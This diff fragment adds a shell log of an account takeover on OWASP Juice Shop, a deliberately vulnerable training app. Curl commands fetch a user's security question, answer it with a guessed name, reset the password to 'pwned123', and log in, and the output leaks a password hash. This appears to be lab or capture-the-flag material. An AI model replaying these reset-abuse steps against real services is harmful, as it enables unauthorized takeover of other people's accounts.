@@ -1,0 +1,9 @@
+$ curl -s -G $URL/rest/user/security-question --data-urlencode email=jim@juice-sh.op
+{"question":{"id":1,"question":"Your eldest siblings middle name?","createdAt":"2026-11-28T13:03:14.657Z","updatedAt":"2026-11-28T13:03:14.657Z"}}
+[HTTP 200]
+$ curl -s -X POST $URL/rest/user/reset-password -H "Content-Type: application/json" \
+    -d '{"email":"jim@juice-sh.op","answer":"Samuel","new":"pwned123","repeat":"pwned123"}'
+{"user":{"id":2,"username":"","email":"jim@juice-sh.op","password":"94c208158b0c4f7f4dc689acc6dcc581","role":"customer","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/d...
+[HTTP 200]
+$ # вхід jim@juice-sh.op / pwned123
+[HTTP 200]
